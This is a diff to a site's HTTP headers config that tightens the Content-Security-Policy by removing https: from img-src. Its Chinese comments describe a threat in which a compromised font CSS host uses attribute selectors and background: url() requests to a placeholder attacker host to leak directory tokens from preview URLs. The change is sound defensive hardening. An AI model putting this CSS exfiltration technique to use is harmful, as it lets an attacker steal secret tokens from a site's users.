@@ -4,7 +4,7 @@
   X-Frame-Options: SAMEORIGIN
   Referrer-Policy: strict-origin-when-cross-origin
   Strict-Transport-Security: max-age=31536000
-  Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline' 'unsafe-eval' https://cdn.jsdelivr.net; style-src 'self' 'unsafe-inline' https://static.zeoseven.com https://cdn.jsdelivr.net; img-src 'self' data: blob: https:; media-src 'self' blob:; connect-src 'self' https://events.vercount.one; font-src 'self' https://static.zeoseven.com data:; object-src 'none'; base-uri 'self'; form-action 'self'; frame-ancestors 'self'; upgrade-insecure-requests
+  Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline' 'unsafe-eval' https://cdn.jsdelivr.net; style-src 'self' 'unsafe-inline' https://static.zeoseven.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; media-src 'self' blob:; connect-src 'self' https://events.vercount.one; font-src 'self' https://static.zeoseven.com data:; object-src 'none'; base-uri 'self'; form-action 'self'; frame-ancestors 'self'; upgrade-insecure-requests
   ! Access-Control-Allow-Origin
 
 # CSP 说明：这个应用没有构建步骤，index.html 里有内联脚本、vue3-sfc-loader
@@ -12,3 +12,14 @@
 # 'unsafe-inline' 和 'unsafe-eval' 去不掉——CSP 在这里只能做到：脚本只允许
 # 来自本站和白名单 CDN（jsdelivr；F10b：jsdmirror 已无处引用，删掉），样式只允许本站和白名单域名，禁止 object/embed、
 # 禁止被其他站点嵌套。想收紧到不含 unsafe-*，需要先上构建步骤（把 SFC 预编译）。
+#
+# X-d2cf25adb9（F10a 链）：字体 CSS 来自 static.zeoseven.com 且无 SRI，
+# 若该站被攻陷，恶意样式表可用属性选择器逐字试探媒体预览 URL 里的目录
+# 令牌，再用 background: url(https://攻击者/...) 把猜测结果发出去。
+# img-src 已收紧为 'self' data: blob:（去掉 https:），background 外发
+# 通道被堵死；本站图片/缩略图/预览都是同源 /raw/，不受影响，代价是
+# 预览内容里引用的外站图片不再加载。残留风险：恶意 CSS 仍可经
+# font-src/style-src 向 zeoseven 自身发请求编码猜测结果，彻底消除需
+# 把字体 CSS 本地化（result.css 存到 assets/ 并改 index.html 引用）或
+# 给它加 SRI——当前构建环境连不上该站，拿不到 CSS 字节，待站主从可达
+# 网络取回后处理。
